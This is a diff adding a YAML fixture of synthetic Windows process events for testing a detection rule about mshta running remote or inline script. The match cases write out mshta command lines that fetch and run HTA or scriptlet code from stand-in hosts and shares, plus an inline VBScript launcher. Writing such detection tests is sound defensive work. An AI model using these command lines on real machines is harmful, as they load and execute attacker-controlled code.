@@ -1,0 +1,35 @@
+# Synthetic events for rules/proc_creation_mshta_remote_or_inline_script.yml
+match:
+  - Image: 'C:\Windows\System32\mshta.exe'
+    OriginalFileName: 'MSHTA.EXE'
+    CommandLine: 'mshta http://198.51.100.7/a.hta'
+  - Image: 'C:\Windows\System32\mshta.exe'
+    OriginalFileName: 'MSHTA.EXE'
+    CommandLine: 'mshta.exe vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc"":close")'
+  - Image: 'C:\Windows\SysWOW64\mshta.exe'
+    OriginalFileName: 'MSHTA.EXE'
+    CommandLine: 'mshta JavaScript:a=GetObject("script:https://example.test/x.sct").Exec();close();'
+  - # HTA on an SMB share.
+    Image: 'C:\Windows\System32\mshta.exe'
+    OriginalFileName: 'MSHTA.EXE'
+    CommandLine: 'mshta.exe \\203.0.113.5\share\a.hta'
+  - # HTA on a WebDAV share, quoted.
+    Image: 'C:\Windows\System32\mshta.exe'
+    OriginalFileName: 'MSHTA.EXE'
+    CommandLine: 'mshta "\\files.example.test@SSL\DavWWWRoot\b.hta"'
+no_match:
+  - Image: 'C:\Windows\System32\mshta.exe'
+    OriginalFileName: 'MSHTA.EXE'
+    CommandLine: 'mshta.exe "C:\Program Files\Contoso\setup.hta"'
+  - # URL in a browser command line.
+    Image: 'C:\Program Files\Mozilla Firefox\firefox.exe'
+    OriginalFileName: 'firefox.exe'
+    CommandLine: 'firefox.exe https://example.test/mshta-guide'
+  - # Local path, single backslashes only.
+    Image: 'C:\Windows\System32\mshta.exe'
+    OriginalFileName: 'MSHTA.EXE'
+    CommandLine: 'mshta.exe C:\Users\alice\Desktop\menu.hta'
+  - # UNC path in a different program's command line.
+    Image: 'C:\Windows\explorer.exe'
+    OriginalFileName: 'EXPLORER.EXE'
+    CommandLine: 'explorer.exe \\fileserver\share'
